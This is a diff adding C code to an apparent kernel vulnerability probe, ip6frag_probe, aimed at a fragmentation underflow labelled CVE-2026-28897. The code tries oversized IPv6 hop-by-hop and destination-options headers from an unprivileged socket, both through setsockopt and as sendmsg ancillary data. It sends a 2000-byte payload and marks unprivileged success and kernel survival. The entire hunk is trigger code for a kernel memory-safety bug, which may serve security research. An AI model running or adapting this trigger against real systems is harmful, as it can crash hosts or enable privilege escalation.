@@ -6519,6 +6519,50 @@ static void ip6frag_probe(void)
     }
     free(buf);
     close(rx); close(tx);
+
+    // CVE-2026-28897 reachability: ip6_output frag underflow needs
+    // hlen+8 > mtu via extension headers. HOPOPTS/DSTOPTS are suser-gated,
+    // but the sendmsg-cmsg and RTHDR-type2 paths may differ.
+    tx = socket(AF_INET6, SOCK_DGRAM, 0);
+    if (tx >= 0) {
+        // try setsockopt HOPOPTS/DSTOPTS (expect EPERM if gated)
+        uint8_t extbuf[2048]; memset(extbuf, 0, sizeof(extbuf));
+        extbuf[0] = 6; // hdr ext len = 6*8+8 = 56 bytes min unit
+        for (unsigned i = 1; i < sizeof(extbuf); i++) extbuf[i] = 1; // PadN
+        errno = 0;
+        int r = setsockopt(tx, IPPROTO_IPV6, IPV6_HOPOPTS,
+                           extbuf, sizeof(extbuf));
+        printf("[ip6fr] HOPOPTS setsockopt 2048 -> r=%d errno=%d%s\n",
+               r, errno, r == 0 ? " <<<UNPRIV-OK" : "");
+        errno = 0;
+        r = setsockopt(tx, IPPROTO_IPV6, IPV6_DSTOPTS,
+                       extbuf, sizeof(extbuf));
+        printf("[ip6fr] DSTOPTS setsockopt 2048 -> r=%d errno=%d%s\n",
+               r, errno, r == 0 ? " <<<UNPRIV-OK" : "");
+
+        // sendmsg cmsg path: IPV6_HOPOPTS as ancillary data
+        char cbuf[CMSG_SPACE(sizeof(extbuf))];
+        memset(cbuf, 0, sizeof(cbuf));
+        struct msghdr mh; memset(&mh, 0, sizeof(mh));
+        mh.msg_name = &a; mh.msg_namelen = sizeof(a);
+        mh.msg_iov = NULL; mh.msg_iovlen = 0;
+        mh.msg_control = cbuf; mh.msg_controllen = sizeof(cbuf);
+        struct cmsghdr *cm = CMSG_FIRSTHDR(&mh);
+        if (cm) {
+            cm->cmsg_level = IPPROTO_IPV6;
+            cm->cmsg_type = IPV6_HOPOPTS;
+            cm->cmsg_len = CMSG_LEN(sizeof(extbuf));
+            memcpy(CMSG_DATA(cm), extbuf, sizeof(extbuf));
+        }
+        uint8_t payload[2000]; memset(payload, 0x33, sizeof(payload));
+        struct iovec iov; iov.iov_base = payload; iov.iov_len = sizeof(payload);
+        mh.msg_iov = &iov; mh.msg_iovlen = 1;
+        errno = 0;
+        ssize_t s = sendmsg(tx, &mh, 0);
+        printf("[ip6fr] sendmsg HOPOPTS cmsg -> %zd errno=%d%s\n",
+               s, errno, s > 0 ? " <<<SENT" : "");
+        close(tx);
+    }
     printf("[ip6fr] done\n");
     sum_line("ip6fr: done - kernel alive");
 }
